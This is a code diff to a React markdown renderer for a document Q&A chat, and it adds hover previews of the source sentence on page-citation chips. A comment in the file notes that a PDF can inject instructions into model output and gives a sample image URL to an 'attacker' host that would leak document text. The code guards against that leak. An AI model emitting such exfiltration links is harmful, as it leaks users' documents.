@@ -1,9 +1,10 @@
 "use client";
-import type { ComponentProps, ElementType } from "react";
+import { useRef, useState, type ComponentProps, type ElementType, type ReactNode } from "react";
 import Markdown, { type Components } from "react-markdown";
 import remarkGfm from "remark-gfm";
-import { claimAround } from "@/lib/cite-highlight";
-import { linkCitations, readCitationHref } from "@/lib/citations";
+import { Tooltip, TooltipContent, TooltipProvider, TooltipTrigger } from "@/components/ui/tooltip";
+import { citationPreview, claimAround } from "@/lib/cite-highlight";
+import { linkCitations, passagesOnPage, readCitationHref, type CitationSource } from "@/lib/citations";
 
 // Renders Tag with fixed classes, dropping the hast `node` prop react-markdown passes in.
 function styled<T extends ElementType>(Tag: T, className: string) {
@@ -53,23 +54,72 @@ function claimOf(chip: HTMLElement) {
 // Model output is untrusted: a PDF can carry instructions that steer the answer. Raw HTML is
 // dropped, URLs go through react-markdown's safe default (no javascript:), and images are not
 // rendered at all, since ![](https://attacker/?q=<document text>) would leak data on load.
-export default function MarkdownMessage({ content, onCite }: { content: string; onCite?: (page: number, document: number, claim?: string) => void }) {
+const chipClass =
+  "mx-0.5 inline-flex items-center rounded border border-brand-line bg-brand-soft px-1.5 align-baseline font-mono text-[11px] font-semibold text-brand-ink transition-colors hover:bg-brand-tint";
+
+type ChipProps = {
+  page: number;
+  document: number;
+  sources?: CitationSource[] | null;
+  onCite: (page: number, document: number, claim?: string) => void;
+  children: ReactNode;
+};
+
+// A [hlm. N] chip. Hover or keyboard focus previews the source sentence; a click opens the
+// viewer. Touch has no hover, so a tap goes straight to the viewer.
+function CitationChip({ page, document, sources, onCite, children }: ChipProps) {
+  const ref = useRef<HTMLButtonElement>(null);
+  const [preview, setPreview] = useState<ReturnType<typeof citationPreview>>(null);
+  const passages = passagesOnPage(sources ?? undefined, page, document);
+  const label = document > 1 ? `Buka dokumen ${document} halaman ${page}` : `Buka halaman ${page} di dokumen`;
+
+  const button = (
+    <button ref={ref} type="button" onClick={(event) => onCite(page, document, claimOf(event.currentTarget))} aria-label={label} className={chipClass}>
+      {children}
+    </button>
+  );
+  if (passages.length === 0) return button;
+
+  return (
+    <Tooltip
+      onOpenChange={(open) => {
+        // Read the answer sentence only when needed: it walks the rendered DOM around the chip.
+        if (open && ref.current) setPreview(citationPreview(passages, claimOf(ref.current)));
+      }}
+    >
+      <TooltipTrigger asChild>{button}</TooltipTrigger>
+      <TooltipContent side="top" className="max-w-xs border-line bg-surface text-left text-ink">
+        {preview && (
+          <>
+            <p className="text-[13px] leading-relaxed">&ldquo;{preview.text}&rdquo;</p>
+            <p className="mt-1.5 text-[11px] text-ink-3">
+              {preview.matched ? "Kalimat sumber" : "Awal potongan sumber"}, {document > 1 ? `dok. ${document} ` : ""}hlm. {page}. Klik untuk membuka.
+            </p>
+          </>
+        )}
+      </TooltipContent>
+    </Tooltip>
+  );
+}
+
+type Props = {
+  content: string;
+  /** The answer's retrieved passages, for the hover preview on citation chips. */
+  sources?: CitationSource[] | null;
+  onCite?: (page: number, document: number, claim?: string) => void;
+};
+
+export default function MarkdownMessage({ content, sources, onCite }: Props) {
   const withCitations: Components = {
     ...components,
     a: ({ node, href, children, ...props }) => {
       void node;
       const citation = readCitationHref(href);
       if (citation && onCite) {
-        const { page, document } = citation;
         return (
-          <button
-            type="button"
-            onClick={(event) => onCite(page, document, claimOf(event.currentTarget))}
-            aria-label={document > 1 ? `Buka dokumen ${document} halaman ${page}` : `Buka halaman ${page} di dokumen`}
-            className="mx-0.5 inline-flex items-center rounded border border-brand-line bg-brand-soft px-1.5 align-baseline font-mono text-[11px] font-semibold text-brand-ink transition-colors hover:bg-brand-tint"
-          >
+          <CitationChip page={citation.page} document={citation.document} sources={sources} onCite={onCite}>
             {children}
-          </button>
+          </CitationChip>
         );
       }
       if (citation) return <span className="font-mono text-[11px] font-semibold text-brand-ink">{children}</span>;
@@ -82,10 +132,12 @@ export default function MarkdownMessage({ content, onCite }: { content: string; 
   };
 
   return (
-    <div className="text-sm leading-relaxed break-words">
-      <Markdown remarkPlugins={[remarkGfm]} components={withCitations} skipHtml disallowedElements={["img"]}>
-        {linkCitations(content)}
-      </Markdown>
-    </div>
+    <TooltipProvider delayDuration={250}>
+      <div className="text-sm leading-relaxed break-words">
+        <Markdown remarkPlugins={[remarkGfm]} components={withCitations} skipHtml disallowedElements={["img"]}>
+          {linkCitations(content)}
+        </Markdown>
+      </div>
+    </TooltipProvider>
   );
 }
